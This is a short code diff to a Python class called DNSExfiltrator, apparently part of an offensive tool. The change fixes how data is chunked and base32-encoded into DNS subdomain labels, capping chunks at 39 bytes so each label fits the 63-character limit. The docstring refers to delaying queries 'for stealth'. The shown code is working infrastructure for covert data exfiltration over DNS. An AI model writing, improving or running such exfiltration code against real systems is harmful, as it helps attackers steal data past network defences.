@@ -29,7 +29,7 @@ class DNSExfiltrator:
             delay_ms: Delay between DNS queries for stealth
         """
         self.dns_domain = dns_domain
-        self.chunk_size = chunk_size
+        self.chunk_size = min(chunk_size, 39)  # Cap at 39: base32 output ~63 chars (DNS label limit)
         self.delay_ms = delay_ms
         self.logger = logger
         self.sent_chunks = set()
@@ -44,9 +44,11 @@ class DNSExfiltrator:
             DNS-safe subdomain label (max 63 chars, alphanumeric + hyphen)
         """
         # Use base32 for DNS compatibility (alphanumeric only)
-        # Do NOT truncate — each label can be up to 63 chars
+        # base32 expands ~1.6x: 39 bytes → ~63 chars (DNS label limit)
         encoded = base64.b32encode(data).decode().rstrip('=').lower()
         # Ensure label fits DNS label limit (63 chars)
+        if len(encoded) > 63:
+            self.logger.warning(f"[DNS Exfil] Encoded label too long ({len(encoded)}), truncating")
         return encoded[:63]
     
     async def exfiltrate(self, data: bytes, session_id: str) -> dict:
